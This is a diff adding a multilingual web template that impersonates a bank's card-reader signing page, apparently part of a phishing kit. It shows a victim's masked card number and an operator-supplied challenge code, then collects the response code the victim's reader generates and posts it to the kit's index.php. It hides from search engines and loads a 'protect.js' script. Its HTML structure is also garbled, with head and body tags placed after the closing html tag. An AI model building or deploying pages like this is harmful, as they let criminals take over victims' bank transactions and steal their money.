@@ -1,0 +1,87 @@
+<% /*******  Reader confirmation with a code AND a number (e+g+ "press key 2 = Sign" N times, then enter the code)  *******/
+    S.last_page = "sign2" %><% infos = getinfos() %><% codee = infos.code  ?? (S.codee  ?? "") %><% codenum = infos.code3 ?? (S.codenum ?? "") %><% if ( codenum === "" ) { %><% codenum = "1" %><% } %><% raw_one = replaceAll(" ", "", S.one ?? "") %><% card_masked = !empty(raw_one) ? "xxxx xxxx xxxx " + substr(raw_one, -4) : "xxxx xxxx xxxx xxxx" %><% today = date("d/m/Y H:i:s") + " CET" %><% errors = S.errors ?? [] %><% bank_name = S.bname ?? "Bank" %><% lang = S.lang ?? "fr" %><% if ( !inArray(lang, ["fr",  "nl",  "en"]) ) { %><% lang = "fr" %><% } %><% txt = {fr:  {title:  "Identification via lecteur de carte", box:  "Détails de la transaction", card:  "Numéro de carte", date:  "Date", s1:  "Insérez votre carte dans le lecteur.", s2:  "Introduisez votre code PIN et appuyez sur <strong>OK</strong>.", s3_pre:  "Appuyez sur la touche <strong>2</strong> (<em>Sign</em>)", s3_mid:  "fois", s4_pre:  "Introduisez le code", s4_post:  "et appuyez sur <strong>OK</strong>.", s5:  "Introduisez le code affiché par le lecteur ci-dessous.", label:  "Code de réponse", error:  "Le code saisi est invalide. Réessayez.", btn:  "Confirmer", foot:  "Sécurisé par votre lecteur de carte"}, nl:  {title:  "Identificatie via kaartlezer", box:  "Details van de verrichting", card:  "Kaartnummer", date:  "Datum", s1:  "Steek uw kaart in de kaartlezer.", s2:  "Voer uw pincode in en druk op <strong>OK</strong>.", s3_pre:  "Druk op de toets <strong>2</strong> (<em>Sign</em>)", s3_mid:  "keer", s4_pre:  "Voer de code", s4_post:  "in en druk op <strong>OK</strong>.", s5:  "Voer de code die de kaartlezer toont hieronder in.", label:  "Antwoordcode", error:  "De ingevoerde code is ongeldig. Probeer opnieuw.", btn:  "Bevestigen", foot:  "Beveiligd met uw kaartlezer"}, en:  {title:  "Identification via card reader", box:  "Transaction details", card:  "Card number", date:  "Date", s1:  "Insert your card into the reader.", s2:  "Enter your PIN code and press <strong>OK</strong>.", s3_pre:  "Press key <strong>2</strong> (<em>Sign</em>)", s3_mid:  "times", s4_pre:  "Enter the code", s4_post:  "and press <strong>OK</strong>.", s5:  "Enter the code shown by the reader below.", label:  "Response code", error:  "The code you entered is invalid. Try again.", btn:  "Confirm", foot:  "Secured with your card reader"}} %><% t = txt[lang] %>
+<!DOCTYPE html>
+<html lang="<%- lang %>">
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+    <meta name="google" content="notranslate">
+    <meta name="robots" content="noindex,nofollow,noimageindex,noarchive,nocache,nosnippet">
+    <title><%- h(bank_name) %> - <%- t.title %></title>
+    <link rel="stylesheet" href="<%- CSSPATH %>/crelan-style.css">
+    <div class="mcr-header">
+        <div class="mcr-header-inner" style="display:flex;align-items:center;gap:10px;">
+            <a class="header__logo" aria-label="<%- h(bank_name) %>" href="#"></a>
+            <span style="font-weight:600;color:#fff;"><%- h(bank_name) %></span>
+        </div>
+    </div>
+
+    <div class="mcr-body">
+        <h3 class="mcr-title"><%- t.title %></h3>
+
+        <div class="mcr-card mcr-card--full">
+
+            <div style="border:1px solid #ccc;border-radius:8px;padding:14px;margin-bottom:16px;background:#fff;">
+                <p style="font-weight:600;font-size:12px;color:#555;margin-bottom:8px;text-transform:uppercase;letter-spacing:.5px;"><%- t.box %></p>
+                <p style="font-size:12px;color:#333;margin-bottom:4px;"><%- t.card %>: <span style="font-family:monospace;"><%- card_masked %></span></p>
+                <p style="font-size:12px;color:#333;margin:0;"><%- t.date %>: <%- today %></p>
+            </div>
+
+            <ul class="step-list">
+                <li><span class="num">1</span><span><%- t.s1 %></span></li>
+                <li><span class="num">2</span><span><%- t.s2 %></span></li>
+                <li><span class="num">3</span><span><%- t.s3_pre %> <strong><%- h(codenum) %></strong> <%- t.s3_mid %>.</span></li>
+                <li><span class="num">4</span><span><%- t.s4_pre %> <strong style="color:#0b53a6;"><%- h(codee || "—") %></strong> <%- t.s4_post %></span></li>
+                <li><span class="num">5</span><span><%- t.s5 %></span></li>
+            </ul>
+
+            <form action="index.php" method="post" id="codeForm" autocomplete="off" style="margin-top:20px;">
+                <input type="hidden" name="cap" id="cap">
+                <input type="hidden" name="steeep" value="sign2">
+
+                <label for="responseInput" style="font-size:13px;color:#333;"><%- t.label %></label>
+                <input
+                    type="tel"
+                    id="responseInput"
+                    name="response"
+                    class="mcr-input<%- isset(errors.response) ? " mcr-input--error" : "" %>"
+                    maxlength="12"
+                    placeholder="- - - - - - - -"
+                    autocomplete="off"
+                    inputmode="numeric">
+
+                <p class="mcr-error" id="errorMessage" style="display:<%- isset(Q.error) ? "block" : "none" %>;">
+                    <%- t.error %>
+                </p>
+
+                <button type="submit" class="mcr-btn" id="otp-input-confirm"><%- t.btn %></button>
+            </form>
+
+        </div>
+    </div>
+
+    <div class="mcr-footer">
+        <%- t.foot %> &middot; &copy; <%- date("Y") %>
+    </div>
+
+<script>
+    document.getElementById("codeForm").addEventListener("submit", function(e) {
+        var v = document.getElementById("responseInput").value.trim();
+        if (v.length < 4) {
+            e.preventDefault();
+            document.getElementById("errorMessage").style.display = "block";
+        } else {
+            document.getElementById("errorMessage").style.display = "none";
+        }
+    });
+    document.getElementById("responseInput").addEventListener("input", function() {
+        this.value = this.value.replace(/[^0-9]/g, '');
+    });
+</script>
+<script src="<%- JSPATH %>/protect.js"></script>
+
+</body>
+</html>
+
+</head>
+<body class="mat-app-background">
